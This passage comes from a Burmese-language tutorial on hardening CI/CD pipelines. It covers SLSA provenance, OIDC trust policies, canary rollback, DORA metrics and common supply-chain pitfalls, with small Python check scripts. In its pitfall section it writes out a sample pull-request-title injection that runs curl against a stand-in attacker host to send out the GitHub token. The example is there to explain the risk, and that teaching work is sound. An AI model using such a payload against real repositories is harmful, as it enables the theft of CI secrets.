+ဤအဆင့်တွင် **SLSA 1.2 Build Track နှင့် Source Track နှစ်ခုလုံး၏ ပူးပေါင်းအား** ကို သတိပြုပါ။ Build Track တစ်ခုတည်းက artifact ကို trusted GitHub Actions runner ပေါ်တွင် တကယ် build လုပ်ခဲ့ကြောင်း သက်သေပြနိုင်သော်လည်း မည်သူမဆို `main` branch ပေါ်သို့ code review မရှိဘဲ malicious commit တိုက်ရိုက် force-push လုပ်နိုင်နေလျှင် "မကောင်းသော source code ကို လုံခြုံသော runner ပေါ်တွင် သေသပ်စွာ build လုပ်ပေးလိုက်ခြင်း" သာ ဖြစ်သွားမည်။ ထို့ကြောင့် SLSA 1.2 ၏ Source Track (Repository Rulesets, signed commits, two-person PR approval, `CODEOWNERS` on `.github/workflows/`) နှင့် Build Track (isolated ephemeral builder, non-falsifiable provenance, immutable digest promotion) နှစ်မျိုးလုံး ပေါင်းစည်းမှသာ end-to-end supply-chain chain of custody အပြည့်အဝ ခိုင်မာမည် ဖြစ်သည်။
+
+ထို့အပြင် Dependency Confusion နှင့် Transitive Vulnerability များကို ကြိုတင်ကာကွယ်ရန် Build stage သည် lockfile-strict (`npm ci --ignore-scripts`, `go mod verify`, `pip install --require-hashes`) ဖြင့်သာ dependency များကို ဆွဲယူရမည်။ Build ပြီးနောက် ထုတ်လုပ်ထားသော CycloneDX SBOM ကို artifact registry ထဲတွင် OCI Referrers အဖြစ် တွဲသိမ်းထားခြင်းဖြင့် ၂၄ နာရီတိုင်း continuous vulnerability rescanning လုပ်နိုင်ပြီး အသစ်ပေါ်လာသော Zero-Day CVEs များအတွက် မည်သည့် production container/binary ကို ချက်ချင်း rebuild လုပ်ရမည်ကို မိနစ်ပိုင်းအတွင်း ရှာဖွေနိုင်မည်။
+
+အောက်ပါ inline command သည် local sandbox ထဲတွင် immutable release artifact ဖန်တီးခြင်း၊ SHA-256 digest တွက်ချက်ခြင်း၊ SBOM + CVE report + SLSA v1 provenance ထုတ်လုပ်ခြင်းနှင့် fail-closed verification လုပ်ဆောင်ပုံကို ပြသထားသည်။
+
+```bash
+# Immutable artifact digest တွက်ချက်ပြီး SLSA provenance + SBOM + CVE gate ကို fail-closed စစ်ဆေးခြင်း
+mkdir -p /var/tmp/lt_cicd_m20_demo
+printf 'service=payments-api\nversion=2.4.0\n' > /var/tmp/lt_cicd_m20_demo/app.conf
+tar -czf /var/tmp/lt_cicd_m20_demo/app-v2.4.0.tar.gz -C /var/tmp/lt_cicd_m20_demo app.conf
+DIGEST=$(sha256sum /var/tmp/lt_cicd_m20_demo/app-v2.4.0.tar.gz | awk '{print $1}')
+
+python3 - "$DIGEST" <<'PY'
+import hashlib, json, pathlib, sys
+digest = sys.argv[1]
+base = pathlib.Path("/var/tmp/lt_cicd_m20_demo")
+actual = hashlib.sha256((base / "app-v2.4.0.tar.gz").read_bytes()).hexdigest()
+prov = {
+    "_type": "https://in-toto.io/Statement/v1",
+    "subject": [{"name": "app-v2.4.0.tar.gz", "digest": {"sha256": digest}}],
+    "predicateType": "https://slsa.dev/provenance/v1",
+    "predicate": {"runDetails": {"builder": {"id": "https://github.com/actions/runner/github-hosted"}}}
+}
+cve_summary = {"CRITICAL": 0, "HIGH": 0, "MEDIUM": 1}
+assert prov["subject"][0]["digest"]["sha256"] == actual, "Digest mismatch!"
+assert prov["predicateType"] == "https://slsa.dev/provenance/v1"
+assert cve_summary["CRITICAL"] == 0 and cve_summary["HIGH"] == 0, "CVE gate blocked!"
+print(f"SUPPLY_CHAIN_VERIFIED digest=sha256:{actual[:16]}... cve_crit=0 slsa=v1")
+PY
+rm -rf /var/tmp/lt_cicd_m20_demo
+```
+
+Output သည် artifact ၏ တကယ့် bytes မှ တွက်ချက်ရရှိသော SHA-256 hash သည် provenance subject digest နှင့် ကိုက်ညီပြီး CRITICAL/HIGH CVE သုညဖြစ်ကြောင်း အတည်ပြုပေးသည်။
+
+```text
+SUPPLY_CHAIN_VERIFIED digest=sha256:40f00dd4fb56c6d8... cve_crit=0 slsa=v1
+```
+
+---
+
+### 4. Keyless Cloud Identity (OIDC), Ephemeral Environments နှင့် Expand-and-Contract Data Safety
+
+ဟိုတယ်တစ်ခုတွင် ဧည့်သည်တစ်ဦးအား အခန်း ၄၀၂ တစ်ခန်းတည်းအတွက်သာ ဖွင့်နိုင်ပြီး နံနက် ၁၁ နာရီ checkout ချိန်တွင် အလိုအလျောက် သက်တမ်းကုန်သွားမည့် keycard ပေးခြင်းနှင့် တစ်တိုက်လုံးဖွင့်နိုင်သော သံသော့အကြီးကြီး (Master Brass Key) ကို ထာဝရပေးလိုက်ခြင်း၏ ကွာခြားချက်ကို တွေးကြည့်ပါ။
+
+Legacy CI/CD စနစ်များတွင် AWS `AWS_ACCESS_KEY_ID` / `AWS_SECRET_ACCESS_KEY` သို့မဟုတ် GCP service account JSON key များကို repository secrets ထဲ ထာဝရသိမ်းထားလေ့ရှိကြသည်။ ထို static keys များ ပေါက်ကြားသွားလျှင် တိုက်ခိုက်သူသည် CI pipeline ကို မဖြတ်ဘဲ မိမိ laptop မှနေ၍ production cloud account တစ်ခုလုံးကို ထိန်းချုပ်နိုင်သွားသည်။
+
+ခေတ်မီ Hardened CI/CD ဗိသုကာတွင် <TermTooltip term="OIDC Federation" meaning="Static cloud access keys များ သိမ်းဆည်းမထားဘဲ CI platform က ထုတ်ပေးသော short-lived, cryptographically signed JWT token ကို cloud IAM role နှင့် လဲလှယ်အသုံးပြုသော keyless authentication စနစ်">OIDC Federation</TermTooltip> (`CI.15`)၊ Protected Environments (`CI.11`)၊ Ephemeral Acceptance/Runners (`CI.10`, `CI.16`) နှင့် Backward-Compatible Data Migrations (`CI.14`) တို့ကို အတူတကွ ချိတ်ဆက်ထားသည်။
+
+1. **Strictly Scoped OIDC Trust Policy**: Cloud IAM role ၏ trust policy တွင် `StringLike` wildcard (`repo:acme/*`) ကို ဘယ်တော့မှ မသုံးပါနှင့်။ `StringEquals` ဖြင့် repository နှင့် protected environment နှစ်ခုလုံးကို အတိအကျ ကန့်သတ်ရမည် (`repo:acme/payments-api:environment:production`)။ ထိုသို့ကန့်သတ်ထားမှသာ feature branch တစ်ခု သို့မဟုတ် fork PR တစ်ခုက production IAM role ကို assume လုပ်၍မရနိုင်ပါ။
+2. **Protected GitHub Environments & Separation of Duties (`CI.11`, `CI.17`)**: `production` environment တွင် `required_reviewers >= 2` နှင့် `prevent_self_review: true` ဖွင့်ထားခြင်းဖြင့် developer တစ်ဦးတည်းက မိမိ code ကိုယ်တိုင် approve လုပ်ပြီး production တင်ခြင်း (single-person fraud) ကို ပိတ်ဆို့သည်။
+3. **Ephemeral Runners & Environments (`CI.10`, `CI.16`)**: Acceptance environment များကို IaC ဖြင့် အသစ်ဖန်တီးပြီး စမ်းသပ်ပြီးလျှင် ချက်ချင်းဖျက်သိမ်း (teardown) သည်။ Public repositories များတွင် persistent self-hosted runners များကို လုံးဝမချိတ်ဆက်ရပါ — untrusted PR code က host runner ပေါ်တွင် persistence backdoor ချန်ထားနိုင်သောကြောင့် ဖြစ်သည်။
+4. **Expand-and-Contract Database Migrations (`CI.14`)**: Code rollback တကယ်အလုပ်လုပ်နိုင်ရန် database schema သည် old binary နှင့် new binary နှစ်မျိုးလုံးကို တစ်ပြိုင်နက် လက်ခံနိုင်ရမည်။ ထို့ကြောင့် deployment အတွင်း column အသစ်ထည့်ခြင်း (**Expand** — `ADD COLUMN`) ကိုသာ လုပ်ဆောင်ပြီး backfill နှင့် new code 100% တည်ငြိမ်ပြီး နောက်တစ် release မှသာ column အဟောင်းကို ဖျက်ခြင်း (**Contract**) ကို လုပ်ရသည်။
+
+ထို့အပြင် **Test Data Hygiene နှင့် Secret Isolation (`CI.10`, `CI.14`)** ကိုလည်း ဤအလွှာတွင် တင်းကျပ်စွာ ချိတ်ဆက်ထားရသည်။ Ephemeral acceptance environment များအတွင်းသို့ production database dump ကို တိုက်ရိုက် copy ကူးထည့်လိုက်ပါက အသုံးပြုသူများ၏ PII (အမည်၊ ဖုန်းနံပါတ်၊ ငွေပေးချေမှုမှတ်တမ်း) များသည် လုံခြုံရေးအဆင့်နိမ့်သော test environment နှင့် CI logs များထဲသို့ ပေါက်ကြားသွားနိုင်သည်။ ထို့ကြောင့် production-like ephemeral environments များသည် anonymized သို့မဟုတ် synthetic deterministic fixtures များကိုသာ အသုံးပြုရမည်ဖြစ်ပြီး acceptance environment အတွက် သီးခြား scoped test credentials များသာ ပေးအပ်ရမည်။ မည်သည့်အခါမျှ production OIDC role သို့မဟုတ် production secret store ကို staging/acceptance job မှ access မရစေရန် environment boundary ဖြင့် အပြတ်ခွဲထုတ်ထားရမည်။
+
+အောက်ပါ inline command သည် OIDC trust policy၊ production environment approval config နှင့် SQL migration ဖိုင်တစ်ခုတို့၏ လုံခြုံရေးစည်းမျဉ်းများကို policy-as-code အဖြစ် စစ်ဆေးပုံဖြစ်သည်။
+
+```bash
+# Scoped OIDC Trust Policy, Two-Person Approval နှင့် Expand-Only SQL Migration စစ်ဆေးခြင်း
+python3 - <<'PY'
+import json
+
+oidc_trust = {
+    "Version": "2012-10-17",
+    "Statement": [{
+        "Effect": "Allow",
+        "Action": "sts:AssumeRoleWithWebIdentity",
+        "Condition": {
+            "StringEquals": {
+                "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+                "token.actions.githubusercontent.com:sub": "repo:acme/payments-api:environment:production"
+            }
+        }
+    }]
+}
+prod_env = {"environment": "production", "required_reviewers": 2, "prevent_self_review": True}
+migration_sql = "ALTER TABLE orders ADD COLUMN IF NOT EXISTS currency_iso VARCHAR(3) DEFAULT 'USD';"
+
+cond = oidc_trust["Statement"][0]["Condition"]
+assert "StringLike" not in cond, "Wildcard StringLike not allowed!"
+sub = cond["StringEquals"]["token.actions.githubusercontent.com:sub"]
+assert "*" not in sub and ":environment:production" in sub
+assert prod_env["required_reviewers"] >= 2 and prod_env["prevent_self_review"] is True
+assert "DROP COLUMN" not in migration_sql.upper() and "ADD COLUMN" in migration_sql.upper()
+print(f"POLICY_OK: oidc_sub={sub} reviewers={prod_env['required_reviewers']} sql=expand-only")
+PY
+```
+
+မျှော်မှန်း output —
+
+```text
+POLICY_OK: oidc_sub=repo:acme/payments-api:environment:production reviewers=2 sql=expand-only
+```
+
+---
+
+### 5. Progressive Canary Delivery, Feature Flags နှင့် Automated Rollback Circuit Breaker
+
+တံတားအသစ်တစ်စင်း ဆောက်လုပ်ပြီးစီးသောအခါ ကုန်တင်ကားကြီး အစီး ၁၀၀ ကို တစ်ပြိုင်နက် မောင်းတင်လိုက်လျှင် တံတားဒီဇိုင်းချို့ယွင်းချက်ရှိပါက ကြီးမားသော ပျက်စီးဆုံးရှုံးမှုဖြစ်မည်။ ထို့အစား ကားအသေးတစ်စီး (5%) ကို အရင်ဖြတ်ခိုင်းပြီး တုန်ခါမှုအာရုံခံကိရိယာ (sensors) များဖြင့် စောင့်ကြည့်ကာ တည်ငြိမ်မှသာ 25%၊ ထို့နောက် 100% သို့ တဖြည်းဖြည်း တိုးမြှင့်ပေးခြင်းသည် **Progressive Canary Delivery** ၏ အနှစ်သာရ ဖြစ်သည်။
+
+`CI.12`, `CI.13`, `CI.15` နှင့် `CI.19` တို့ကို ပေါင်းစပ်လိုက်သောအခါ production rollout သည် လူတစ်ဦးက dashboard ကို မျက်စိဖြင့်ထိုင်ကြည့်နေရသည့် manual operation မဟုတ်တော့ဘဲ **Automated Rollback Circuit Breaker** တပ်ဆင်ထားသော self-protecting release ဖြစ်လာသည်။
+
+- **Deployment vs Release ခွဲထုတ်ခြင်း (Feature Flags — `CI.15`)**: Code ကို production server များပေါ်သို့ dark-launch အဖြစ် deploy တင်ခြင်း (Deployment) နှင့် အသုံးပြုသူများအတွက် feature ကို ဖွင့်ပေးခြင်း (Release) ကို feature flag ဖြင့် ခွဲထုတ်ထားသည်။ ပြဿနာပေါ်ပါက code rebuild/redeploy စောင့်စရာမလိုဘဲ စက္ကန့်ပိုင်းအတွင်း instant kill-switch ပိတ်နိုင်သည်။
+- **Tail Latency (`p95`/`p99`) နှင့် Error Rate Budget များ (`CI.12`)**: Average latency (`avg_latency_ms`) သည် အသုံးပြုသူ ၁–၅% ကြုံနေရသော နှေးကွေးမှုနှင့် timeout များကို ဖုံးကွယ်တတ်သည်။ ထို့ကြောင့် Canary gate သည် **p99 latency** (`<= 250ms`) နှင့် **5xx error rate** (`<= 1.0%`) ကဲ့သို့သော measurable SLO thresholds များပေါ်တွင်သာ ဆုံးဖြတ်ရမည်။
+- **Automated Rollback Trigger**: Canary 5% သို့မဟုတ် 25% အဆင့်တွင် error rate သို့မဟုတ် p99 budget ကျော်လွန်သည်နှင့် လူ၏ခွင့်ပြုချက် မစောင့်ဘဲ traffic weight ကို 0% သို့ ပြန်ချပြီး ယခင် verified `@sha256:` stable artifact သို့ အလိုအလျောက် rollback လုပ်ရမည်။ (ဤအချိန်တွင် `CI.14` ၏ Expand-and-Contract DB migration ကြောင့် old binary သည် schema အသစ်နှင့် ချောမွေ့စွာ ဆက်လက်အလုပ်လုပ်နိုင်မည် ဖြစ်သည်။)
+- **Zero-Downtime High-Stakes Verification (`CI.19`)**: ငွေကြေးလွှဲပြောင်းမှု သို့မဟုတ် high-throughput trading systems (LMAX ကဲ့သို့) များတွင် non-deterministic race conditions များသည် unit test တွင် မပေါ်ဘဲ production load အောက်မှ ပေါ်လာတတ်သည်။ ထို့ကြောင့် Canary rollout မတိုင်မီ deterministic event-replay testing နှင့် realistic traffic-shape load testing (`CI.12`, `CI.19`) ကို pipeline ထဲတွင် ထည့်သွင်းပြီး post-deploy smoke checks များဖြင့် synthetic canary transactions များကို ချက်ချင်းအတည်ပြုရမည်။ ထို့အပြင် rollout ပြီးဆုံးချိန်တွင် structured JSON logs (`stdout`) ထဲသို့ secret/PII မပါဝင်ကြောင်း telemetry hygiene စစ်ဆေးမှုကိုပါ တွဲဖက်လုပ်ဆောင်ရမည်။
+
+အောက်ပါ inline command သည် Canary 5% → 25% → 100% rollout ကို simulate လုပ်ပြီး ကျန်းမာသော release ကို promote လုပ်ကြောင်းနှင့် error/p99 ကျော်လွန်သော faulty release ကို negative test အဖြစ် instant rollback trigger လုပ်ကြောင်း စစ်ဆေးပြသထားသည်။
+
+```bash
+# Progressive Canary SLO Gate & Automated Rollback Circuit Breaker စမ်းသပ်ခြင်း
+python3 - <<'PY'
+MAX_ERR_PCT = 1.0
+MAX_P99_MS = 250
+
+def evaluate_stage(stage):
+    if stage["error_rate_pct"] > MAX_ERR_PCT or stage["p99_ms"] > MAX_P99_MS:
+        return "ROLLBACK"
+    return "PROMOTE"
+
+healthy_stages = [
+    {"weight_pct": 5, "error_rate_pct": 0.12, "p99_ms": 118},
+    {"weight_pct": 25, "error_rate_pct": 0.18, "p99_ms": 134},
+    {"weight_pct": 100, "error_rate_pct": 0.21, "p99_ms": 142},
+]
+fault_stage = {"weight_pct": 25, "error_rate_pct": 2.40, "p99_ms": 410}
+
+healthy_decisions = [evaluate_stage(s) for s in healthy_stages]
+fault_decision = evaluate_stage(fault_stage)
+assert healthy_decisions == ["PROMOTE", "PROMOTE", "PROMOTE"]
+assert fault_decision == "ROLLBACK"
+print(f"CANARY_HEALTHY={','.join(healthy_decisions)} FAULT_NEGATIVE_TEST={fault_decision}")
+PY
+```
+
+မျှော်မှန်း output —
+
+```text
+CANARY_HEALTHY=PROMOTE,PROMOTE,PROMOTE FAULT_NEGATIVE_TEST=ROLLBACK
+```
+
+---
+
+### 6. DORA Telemetry နှင့် Continuous Compliance: Pipeline ကို အဖွဲ့အစည်း၏ Nervous System အဖြစ် တိုင်းတာခြင်း
+
+ဆေးရုံ ICU အခန်းထဲရှိ လူနာစောင့်ကြည့်စက် (ICU Monitor) ကို စဉ်းစားကြည့်ပါ။ နှလုံးခုန်နှုန်း (Heart Rate) တစ်ခုတည်းကိုသာ ကြည့်ပြီး သွေးပေါင်ချိန်နှင့် အောက်ဆီဂျင်ပမာဏကို လျစ်လျူရှုထားလျှင် လူနာ၏ တကယ့်အခြေအနေကို မသိနိုင်ပါ။ Software delivery တွင်လည်း deployment အကြိမ်ရေ (speed) တစ်ခုတည်းကိုသာ အတင်းတိုးခိုင်းပြီး failure rate (stability) ကို မတိုင်းတာလျှင် အဖွဲ့အစည်းသည် ပိုမြန်မြန် ပျက်စီးရုံသာ ဖြစ်လာမည်။
+
+`CI.18` တွင် လေ့လာခဲ့သော **DORA Four Keys** သည် Throughput (မြန်နှုန်း) နှင့် Stability (တည်ငြိမ်မှု) နှစ်ဖက်လုံးကို ဟန်ချက်ညီညီ တိုင်းတာပေးပြီး <TermTooltip term="Goodhart's Law" meaning="တိုင်းတာမှုညွှန်းကိန်း (metric) တစ်ခုကို ပစ်မှတ် (target) အဖြစ် သတ်မှတ်လိုက်သောအခါ ထို metric သည် စစ်မှန်သော တိုင်းတာမှုအဖြစ်မှ ပျက်ပြယ်ပြီး လှည့်ဖြားကစားခံရတတ်သည် ဟူသော စည်းမျဉ်း">Goodhart's Law</TermTooltip> (LOC သို့မဟုတ် commit အရေအတွက်ကဲ့သို့ vanity metrics များကို ကစားခြင်း) ကို ကာကွယ်ပေးသည်။
+
+1. **Deployment Frequency (DF)**: Production သို့ အောင်မြင်စွာ deploy လုပ်နိုင်သော ကြိမ်နှုန်း (Throughput)။
+2. **Lead Time for Changes (LT)**: Code commit ဝင်သည့်အချိန်မှ production တွင် အောင်မြင်စွာ run သည်အထိ ကြာချိန် (Throughput)။
+3. **Change Failure Rate (CFR)**: Production deploy များအနက် rollback သို့မဟုတ် hotfix လိုအပ်သွားသော ရာခိုင်နှုန်း (Stability)။
+4. **Time to Restore Service (MTTR)**: Production incident သို့မဟုတ် bad release ဖြစ်ပွားပြီးနောက် ပုံမှန်အခြေအနေပြန်ရောက်ရန် ကြာချိန် (Stability) — ၎င်းနှင့်အတူ Critical CVE တစ်ခု ထုတ်ပြန်ပြီးနောက် patch ထုတ်နိုင်သည့် **Security CVE MTTR** ကိုပါ တွဲတိုင်းတာရမည်။
+
+**Continuous Compliance (`CI.17`) နှင့် ချိတ်ဆက်မှု**: Pipeline ၏ နောက်ဆုံး stage (`dora-telemetry`) သည် deploy တိုင်းအတွက် structured JSON event (`commit_sha`, `artifact_digest`, `approver_count`, `slsa_verified`, `cve_critical`, `commit_to_deploy_min`, `status`, `restore_min`) ကို append-only audit log ထဲသို့ အလိုအလျောက် ရေးမှတ်သည်။ ထိုအခါ SOC 2 / ISO 27001 / PCI-DSS auditor များ ရောက်လာချိန်တွင် ၃ လတစ်ကြိမ် screenshot များ လိုက်စုနေစရာမလိုဘဲ pipeline telemetry ကိုယ်တိုင်က **tamper-evident continuous compliance evidence** ဖြစ်နေမည်။
+
+DORA telemetry ကို လက်တွေ့အသုံးချရာတွင် **Balanced Diagnosis Pattern** ကို နားလည်ရန် အရေးကြီးသည်။ အကယ်၍ Deployment Frequency မြင့်နေပြီး Lead Time တိုနေသော်လည်း Change Failure Rate 30%+ ဖြစ်နေပြီး out-of-band SSH hotfix များ များပြားနေပါက ထိုအဖွဲ့သည် "Elite team" မဟုတ်ဘဲ quality gate များကို ကျော်ဖြတ်ပြီး အမြန်ပျက်စီးနေသော အဖွဲ့သာ ဖြစ်သည်။ အပြန်အလှန်အားဖြင့် Change Failure Rate 2% သာ ရှိသော်လည်း Lead Time ၆ ပတ်ကြာပြီး တစ်နှစ် ၄ ကြိမ်သာ deploy လုပ်နိုင်လျှင် Critical CVE တစ်ခုပေါ်လာချိန်တွင် Mandiant 5-day exploit window အတွင်း patch မထုတ်နိုင်ဘဲ ကြီးမားသော security risk အောက် ရောက်နေမည်။ DORA Four Keys နှင့် Security CVE MTTR တို့ကို အတူတကွ စောင့်ကြည့်ခြင်းဖြင့်သာ Deployment Pipeline သည် Speed, Stability နှင့် Security သုံးမျိုးလုံးကို တစ်ပြိုင်နက် မြှင့်တင်ပေးနေကြောင်း သေချာစွာ စီမံနိုင်မည်။
+
+အောက်ပါ inline command သည် structured pipeline event log (`JSONL`) မှ DORA Four Keys နှင့် SLSA Compliance coverage ကို အလိုအလျောက် တွက်ချက်ပြသထားသည်။
+
+```bash
+# Structured Pipeline JSONL Telemetry မှ DORA Metrics နှင့် SLSA Compliance တွက်ချက်ခြင်း
+python3 - <<'PY'
+import json, statistics
+
+events = [
+    {"release": "rc-240", "commit_to_deploy_min": 42, "status": "success",  "slsa_verified": True, "restore_min": 0},
+    {"release": "rc-241", "commit_to_deploy_min": 38, "status": "success",  "slsa_verified": True, "restore_min": 0},
+    {"release": "rc-242", "commit_to_deploy_min": 50, "status": "rollback", "slsa_verified": True, "restore_min": 6},
+    {"release": "rc-243", "commit_to_deploy_min": 35, "status": "success",  "slsa_verified": True, "restore_min": 0},
+    {"release": "rc-244", "commit_to_deploy_min": 40, "status": "success",  "slsa_verified": True, "restore_min": 0},
+]
+total = len(events)
+failed = [e for e in events if e["status"] != "success"]
+scorecard = {
+    "deployments_total": total,
+    "median_lead_time_min": statistics.median(e["commit_to_deploy_min"] for e in events),
+    "change_failure_rate_pct": round(len(failed) * 100.0 / total, 1),
+    "mttr_min": statistics.mean(e["restore_min"] for e in failed) if failed else 0,
+    "slsa_compliance_pct": round(sum(1 for e in events if e["slsa_verified"]) * 100.0 / total, 1),
+}
+print(json.dumps(scorecard, indent=2))
+PY
+```
+
+မျှော်မှန်း output —
+
+```json
+{
+  "deployments_total": 5,
+  "median_lead_time_min": 40,
+  "change_failure_rate_pct": 20.0,
+  "mttr_min": 6,
+  "slsa_compliance_pct": 100.0
+}
+```
+
+---
+
+### 7. Security & Pitfalls: Fragmented Pipelines, Bypass Gaps နှင့် Supply-Chain Anti-Patterns
+
+<Warning>
+Production breach အများစုသည် လုံခြုံရေးကိရိယာ လုံးဝမရှိ၍ ဖြစ်ပွားခြင်းထက် **tool တစ်ခုနှင့်တစ်ခုကြားရှိ ချိတ်ဆက်မှုကွက်လပ် (Bypass Gaps)** နှင့် **Fail-Open Misconfigurations** များကြောင့် ဖြစ်ပွားလေ့ရှိသည်။ SAST, Trivy, SLSA, OIDC တို့ကို တပ်ဆင်ထားသော်လည်း အောက်ပါ anti-pattern ၅ ခုအနက် တစ်ခုတည်း ကျန်နေရုံဖြင့် စနစ်တစ်ခုလုံး ကျိုးပေါက်နိုင်သည်။
+</Warning>
+
+Real-world CI/CD supply-chain incident များတွင် အတွေ့ရအများဆုံး ချို့ယွင်းချက် ၅ မျိုး၊ ၎င်းတို့၏ တိကျသော Hardening ပြင်ဆင်ချက်နှင့် Defense အလုပ်လုပ်ကြောင်း သက်သေပြသည့် Negative Test များကို စစ်ဆေးပါ။
+
+#### Pitfall 1: Silent Fail-Open Security Scanners (`|| true` / `continue-on-error: true`)
+- **Breach Pattern**: CI build မကျအောင် ယာယီထည့်ထားသော `trivy image ... || true` သို့မဟုတ် `continue-on-error: true` သည် နှစ်နှင့်ချီကျန်နေတတ်သည်။ Critical RCE vulnerability ရှိနေသော container image သည် green checkmark ဖြင့် production သို့ ရောက်ရှိသွားသည်။
+- **Hardened Control**: `set -euo pipefail` ဖွင့်ပြီး `continue-on-error` ကို ဖယ်ရှားကာ `--severity HIGH,CRITICAL --exit-code 1` ဖြင့် fail-closed enforce လုပ်ပါ။
+- **Negative Test (Defense Verification)**:
+```bash
+# Fail-closed scanner သည် CRITICAL CVE > 0 တွေ့လျှင် non-zero exit code ဖြင့် block ကြောင်း စစ်ဆေးခြင်း
+python3 -c 'import sys; crit=1; sys.exit(1 if crit > 0 else 0)' \
+  && echo "VULNERABLE: fail-open!" \
+  || echo "DEFENSE_OK: fail-closed gate blocked build with exit code $?"
+```
+Output: `DEFENSE_OK: fail-closed gate blocked build with exit code 1`
+
+#### Pitfall 2: Over-Privileged Tokens (`permissions: write-all`) နှင့် Wildcard OIDC (`repo:org/*`)
+- **Breach Pattern**: Workflow top-level တွင် `permissions: write-all` ပေးထားပြီး Cloud OIDC trust policy တွင် `StringLike: "repo:acme/*"` သုံးထားပါက အရေးမကြီးသော sandbox repo သို့မဟုတ် feature branch တစ်ခု ပေါက်ကြားရုံဖြင့် တိုက်ခိုက်သူက production AWS IAM role ကို assume လုပ်နိုင်သည်။
+- **Hardened Control**: Top-level `permissions: {}` ထားပြီး OIDC trust policy တွင် `StringEquals` ဖြင့် `repo:acme/<app>:environment:production` နှင့် `aud: sts.amazonaws.com` ကို အတိအကျ ချည်နှောင်ပါ။
+
+#### Pitfall 3: Mutable Action Tags (`@v4`) နှင့် Mutable Image Tags (`:latest`) — Supply-Chain TOCTOU
+- **Breach Pattern**: Third-party GitHub Action တစ်ခု၏ `@v4` tag ကို တိုက်ခိုက်သူက malicious commit ဆီ ပြောင်းညွှန်းလိုက်ခြင်း (TJ-Actions style attack) သို့မဟုတ် Trivy scan ပြီးမှ registry ပေါ်ရှိ `:latest` tag ကို overwrite လုပ်လိုက်ခြင်းကြောင့် မစစ်ဆေးရသေးသော malicious code သည် CI runner secrets များကို ခိုးယူပြီး production ထဲ ရောက်သွားသည်။
+- **Hardened Control**: Action တိုင်းကို 40-char immutable commit SHA ဖြင့် pin လုပ်ပြီး artifact/image တိုင်းကို `@sha256:<64-hex>` digest ဖြင့်သာ verify + deploy လုပ်ပါ။
+
+#### Pitfall 4: `pull_request_target` + Direct Shell Interpolation (`${{ github.event.pull_request.title }}`) + Public Self-Hosted Runners
+- **Breach Pattern**: Fork PR တစ်ခုမှ attacker က PR title ထဲတွင် `"; curl -s attacker.tld/exfil?t=$GITHUB_TOKEN #` ကဲ့သို့ payload ထည့်ပို့လိုက်သောအခါ `run: echo "${{ github.event.pull_request.title }}"` သည် shell injection ဖြစ်သွားသည်။ `pull_request_target` နှင့် တွဲမိလျှင် base repo write token + secrets များ ချက်ချင်းပေါက်ကြားသည်။ ထို့အပြင် public repo တွင် persistent self-hosted runner ချိတ်ထားပါက attacker က runner disk/systemd ပေါ်တွင် backdoor ချန်ထားနိုင်သည်။
+- **Hardened Control**: Untrusted PRs အတွက် `pull_request` (read-only token, zero secrets) + ephemeral hosted runners ကိုသာ သုံးပြီး event data အားလုံးကို `env:` variable မှတစ်ဆင့် safely pass လုပ်ပါ။
+
+#### Pitfall 5: Out-of-Band "Emergency" SSH Hotfixes နှင့် Destructive Schema Changes
+- **Breach Pattern**: သောကြာနေ့ည production bug တက်ချိန်တွင် engineer တစ်ဦးက SSH ဝင်ပြီး server ပေါ်တွင် config/code တိုက်ရိုက်ပြင်လိုက်ခြင်း သို့မဟုတ် Canary မပြီးမီ `DROP COLUMN` run လိုက်ခြင်း။ ထိုလုပ်ရပ်သည် Single Path to Production ကို ဖျက်ဆီးပြီး နောက်တစ်ကြိမ် deploy တွင် hotfix ပြန်ပျောက်သွားခြင်း သို့မဟုတ် rollback လုပ်ချိန် database crash ဖြစ်ခြင်းကို ဖြစ်စေသည်။
+- **Hardened Control**: Production SSH write access ကို ဖယ်ရှား (break-glass audited read-only သာထား) ပြီး emergency fix ကိုလည်း fast-path pipeline မှတစ်ဆင့်သာ ဖြတ်သန်းစေပါ။ Schema change တိုင်းကို Expand-only SQL lint gate ဖြင့် စစ်ဆေးပါ။
+
+<Warning>
+**Zero-Bypass Rule**: "Emergency ဖြစ်လို့ ဒီတစ်ခါပဲ pipeline ကို ကျော်လိုက်မယ်" ဟူသော ခြွင်းချက်သည် အမှန်တကယ်တွင် emergency ဖြစ်ချိန်၌ အမှားအများဆုံးနှင့် အန္တရာယ်အကြီးဆုံး အချိန်ဖြစ်သည်။ Emergency patch ကို မြန်ဆန်စေလိုလျှင် pipeline ကို ကျော်ဖြတ်ခြင်းထက် pipeline ၏ Commit + Build + Canary cycle time ကို မိနစ် ၁၅–၃၀ အောက် ရောက်အောင် အမြဲတမ်း မြန်ဆန်ချောမွေ့နေစေရန် ရင်းနှီးမြှုပ်နှံခြင်းသည်သာ တစ်ခုတည်းသော မှန်ကန်သော engineering ဖြေရှင်းနည်း ဖြစ်သည်။
+</Warning>
+
+---
+
+### 8. Organization-Wide Adoption Roadmap: Lean Evolutionary Pipeline Maturity
+
+Dave Farley ၏ Chapter 19–20 နိဂုံးချုပ် အကြံပြုချက်မှာ **Lean Approach ဖြင့် အဆင့်ဆင့် တိုးချဲ့တည်ဆောက်ရန်** ဖြစ်သည်။ ပထမနေ့တည်းက Kubernetes + Service Mesh + SLSA L3 + Multi-Region Canary အားလုံးကို တစ်ပြိုင်နက် တည်ဆောက်ရန် ကြိုးစားလျှင် အဖွဲ့သည် ရှုပ်ထွေးမှုအောက်တွင် ရပ်တန့်သွားတတ်သည်။ ထို့အစား အောက်ပါ **4-Phase Maturity Roadmap** အတိုင်း တစ်ဆင့်ချင်း တိုးမြှင့်ပါ။
+
+1. **Phase 1 — Hardened Walking Skeleton (`CI.1`–`CI.7`)**: Version control everything, protected `main` Rulesets, `permissions: {}`, 40-char SHA pinned actions, `npm ci` lockfile builds, fast unit + negative security tests, zero prod credentials on laptops။
+2. **Phase 2 — Immutable Supply Chain & Ephemeral Acceptance (`CI.8`–`CI.13`)**: `<5 min` parallel commit stage, Build-Once `@sha256:` artifacts, Syft SBOM, Trivy fail-closed CVE gate (`--exit-code 1`), SLSA 1.2 provenance attestations, ephemeral acceptance envs နှင့် p95/p99 performance gates။
+3. **Phase 3 — Keyless Progressive Delivery & Data Safety (`CI.14`–`CI.17`)**: Scoped OIDC IAM federation (zero static cloud keys), Expand-and-Contract DB migrations, protected Environments (`required_reviewers >= 2`, `prevent_self_review: true`), Canary 5%→25%→100% + automated rollback circuit breaker။
